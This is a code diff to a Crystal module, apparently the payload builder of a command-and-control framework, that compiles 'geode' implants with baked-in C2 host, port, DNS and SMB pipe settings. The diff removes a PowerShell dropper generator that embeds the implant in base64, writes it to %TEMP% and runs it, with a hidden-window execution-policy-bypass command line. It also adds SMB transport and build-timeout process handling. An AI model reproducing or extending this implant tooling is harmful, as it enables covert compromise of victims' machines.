@@ -24,7 +24,6 @@ module Halite
 
     def self.payload_file(id : Int64, artifact : String) : String
       name = case artifact
-             when "ps1" then "geode.ps1"
              when "bin" then "geode.bin"
              else "geode.exe"
              end
@@ -115,14 +114,45 @@ module Halite
         "HALITE_HASH_SALT=#{salt}",
       ]
 
-      proc = Process.new("make", args, output: Process::Redirect::Pipe, error: Process::Redirect::Pipe)
+      proc =
+        begin
+          # Run make in its OWN session where setsid(1) is available
+          # (Linux): the timeout kill below then signals the whole
+          # process group, so compiler children that outlive `make` die
+          # with it instead of holding the output pipes open as orphans.
+          # Without setsid (or if it vanishes mid-run), fall back to the
+          # single-process kill.
+          Process.new("setsid", ["make"] + args,
+            output: Process::Redirect::Pipe, error: Process::Redirect::Pipe)
+        rescue File::NotFoundError
+          Process.new("make", args,
+            output: Process::Redirect::Pipe, error: Process::Redirect::Pipe)
+        end
       stdout_io = IO::Memory.new
       stderr_io = IO::Memory.new
-      spawn { IO.copy(proc.output.not_nil!, stdout_io) }
-      spawn { IO.copy(proc.error.not_nil!, stderr_io) }
+      # The copy fibers signal completion so the log is assembled AFTER
+      # they finish: the pipes close only when the process (and any group
+      # member still holding a write end) exits, and assembling earlier
+      # missed trailing compiler output.
+      copied = Channel(Nil).new(2)
+      spawn do
+        begin
+          IO.copy(proc.output.not_nil!, stdout_io)
+        rescue
+        end
+        copied.send(nil)
+      end
+      spawn do
+        begin
+          IO.copy(proc.error.not_nil!, stderr_io)
+        rescue
+        end
+        copied.send(nil)
+      end
 
-      # Run the build on a fiber and race it against the timeout; on timeout
-      # kill make and drain the pipes so the copy fibers can finish.
+      # Run the build on a fiber and race it against the timeout; on
+      # timeout kill the process (group, where available) and let the
+      # bounded drain below let the copy fibers finish.
       finished = Channel(Process::Status?).new(1)
       spawn do
         begin
@@ -140,7 +170,17 @@ module Halite
       when timeout(BUILD_TIMEOUT)
         timed_out = true
         begin
-          proc.signal(Signal::KILL)
+          {% if flag?(:linux) %}
+            # Signal the whole process group (make + its recipe
+            # children): the child is its own group leader when the
+            # setsid wrapper was used; the negative-pid kill fails
+            # otherwise (ESRCH), so fall back to the single process.
+            if LibC.kill(-proc.pid.to_i, Signal::KILL.value) != 0
+              proc.signal(Signal::KILL)
+            end
+          {% else %}
+            proc.signal(Signal::KILL)
+          {% end %}
         rescue
         end
         spawn do
@@ -151,6 +191,16 @@ module Halite
         end
       end
 
+      # Bounded drain: wait for the copy fibers before assembling the
+      # log, so a wedged orphan (the no-setsid fallback) cannot pin the
+      # build fiber forever.
+      2.times do
+        select
+        when copied.receive
+        when timeout(5.seconds)
+        end
+      end
+
       log = String.build do |io|
         io << stdout_io.to_s
         io << stderr_io.to_s unless stderr_io.to_s.empty?
@@ -158,44 +208,9 @@ module Halite
       log += "\n[build timed out after #{BUILD_TIMEOUT}]\n" if timed_out
 
       if !timed_out && status && status.success? && File.file?(out_path)
-        artifact_path = out_path
-        if payload.artifact == "ps1"
-          artifact_path = wrap_ps1(out_path)
-        end
-        {status: "ready", size: File.size(artifact_path).to_i64, log: log}
+        {status: "ready", size: File.size(out_path).to_i64, log: log}
       else
         {status: "failed", size: Int64.new(0), log: log}
-      end
-    end
-
-    # Produces the ps1 artifact for *exe_path*: a PowerShell dropper script
-    # with the binary base64-embedded in a literal here-string, so the whole
-    # implant ships as one file that decodes itself to %TEMP% and runs.
-    private def wrap_ps1(exe_path : String) : String
-      ps1_path = File.join(File.dirname(exe_path), "geode.ps1")
-      encoded = Base64.strict_encode(File.read(exe_path))
-      File.write(ps1_path, dropper_script(encoded))
-      ps1_path
-    end
-
-    # ASCII-only with CRLF endings (PowerShell 5.1 misreads non-ASCII in
-    # BOM-less .ps1 files); base64 is wrapped at 76 columns for humans.
-    private def dropper_script(base64 : String) : String
-      String.build do |io|
-        io << "# geode implant dropper - the Windows implant, base64-embedded.\r\n"
-        io << "# Run on the target: powershell -nop -w hidden -ExecutionPolicy Bypass -File dropper.ps1\r\n"
-        io << "$ErrorActionPreference = 'Stop'\r\n"
-        io << "$exePath = Join-Path $env:TEMP ('geode_' + [Guid]::NewGuid().ToString('N') + '.exe')\r\n"
-        io << "[IO.File]::WriteAllBytes($exePath, [Convert]::FromBase64String(@'\r\n"
-        bytes = base64.to_slice
-        offset = 0
-        while offset < bytes.size
-          end_index = Math.min(offset + 76, bytes.size)
-          io << String.new(bytes[offset, end_index - offset]) << "\r\n"
-          offset = end_index
-        end
-        io << "'@)\r\n"
-        io << "Start-Process -FilePath $exePath\r\n"
       end
     end
 
@@ -214,6 +229,9 @@ module Halite
     # the listener route before they get here. Public so the specs can pin
     # the baked defines (the stub-tree builds never see them).
     def defines_for(payload : Payload) : String
+      if payload.transport == "smb" && payload.profile
+        raise ArgumentError.new("smb payloads do not support profiles or crypt")
+      end
       String.build do |io|
         io << "-DHALITE_HOST='\"" << payload.host << "\"'"
         io << " -DHALITE_PORT=" << payload.port.to_s
@@ -246,10 +264,62 @@ module Halite
           # domain rides along as a define.
           io << " -DHALITE_DNS_DOMAIN='\"" << payload.dns_domain.not_nil! << "\"'"
         end
+        if payload.transport == "smb"
+          pipe = payload.pipe_path ||
+            raise ArgumentError.new("smb payload is missing its pipe_path")
+          # Backslashes must survive both the make recipe shell and the C
+          # compiler. Quote the complete C literal for the shell, and escape
+          # quotes/backslashes/control bytes for C; single quotes in a pipe
+          # name use the standard shell '"'"' escape.
+          io << " -DHALITE_PIPE_PATH=" << shell_quote(c_string_literal(pipe))
+        end
         if payload.debug
           # Debug builds light up the implant's stderr logging (util.h).
           io << " -DHALITE_DEBUG"
         end
+      end
+    end
+
+    # C string literal used by the SMB define. Work on UTF-8 bytes so an
+    # octal escape always denotes exactly one byte, including for non-ASCII
+    # pipe names.
+    private def c_string_literal(value : String) : String
+      String.build do |io|
+        io.write_byte 0x22_u8
+        value.to_slice.each do |byte|
+          case byte
+          when 0x22_u8 then io << "\\\""
+          when 0x5c_u8 then io << "\\\\"
+          else
+            if byte < 0x20_u8 || byte > 0x7e_u8
+              io << sprintf("\\%03o", byte)
+            else
+              io.write_byte byte
+            end
+          end
+        end
+        io.write_byte 0x22_u8
+      end
+    end
+
+    # Single-quote one shell word. The C literal's double quotes must reach
+    # the compiler, while shell metacharacters and single quotes in a valid
+    # pipe name must never become recipe syntax.
+    private def shell_quote(value : String) : String
+      String.build do |io|
+        io.write_byte 0x27_u8
+        value.each_char do |c|
+          if c.ord == 0x27
+            io << "'\"'\"'"
+          elsif c.ord == 0x24
+            # make expands dollars again when the recipe is rendered; $$ is
+            # the literal-dollar escape through that second expansion pass.
+            io << "$$"
+          else
+            io << c
+          end
+        end
+        io.write_byte 0x27_u8
       end
     end
 
